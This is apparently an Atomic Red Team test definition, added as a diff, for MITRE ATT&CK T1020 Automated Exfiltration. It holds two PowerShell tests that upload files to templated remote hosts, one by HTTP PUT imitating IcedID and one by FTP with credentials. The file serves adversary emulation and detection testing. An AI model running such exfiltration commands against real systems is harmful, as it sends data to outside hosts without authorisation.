@@ -1,0 +1,19 @@
+{
+  "ID": "T1020",
+  "Title": "Automated Exfiltration",
+  "Description": "This technique uses automated processes to collect and exfiltrate data from a compromised system over a network channel.",
+  "atomic_tests": [
+    {
+      "title": "IcedID Botnet HTTP PUT",
+      "auto_generated_guid": "9c780d3d-3a14-4278-8ee5-faaeb2ccfbe0",
+      "description": "Creates a text file and uploads it to a remote server via an HTTP PUT request, replicating IcedID botnet exfiltration behavior.",
+      "command": "$fileName = \"#{file}\"\n$url = \"#{domain}\"\n$file = New-Item -Force $fileName -Value \"This is ART IcedID Botnet Exfil Test\"\n$contentType = \"application/octet-stream\"\ntry {Invoke-WebRequest -Uri $url -Method Put -ContentType $contentType -InFile $fileName} catch{}"
+    },
+    {
+      "title": "Exfiltration via Encrypted FTP",
+      "auto_generated_guid": "5b380e96-b0ef-4072-8a8e-f194cb9eb9ac",
+      "description": "Creates a sample data file and uploads it to a remote FTP server to simulate encrypted file exfiltration.",
+      "command": "$sampleData = \"Sample data for exfiltration test\"\nSet-Content -Path \"#{sampleFile}\" -Value $sampleData\n$ftpUrl = \"#{ftpServer}\"\n$creds = Get-Credential -Credential \"#{credentials}\"\nInvoke-WebRequest -Uri $ftpUrl -Method Put -InFile \"#{sampleFile}\" -Credential $creds"
+    }
+  ]
+}
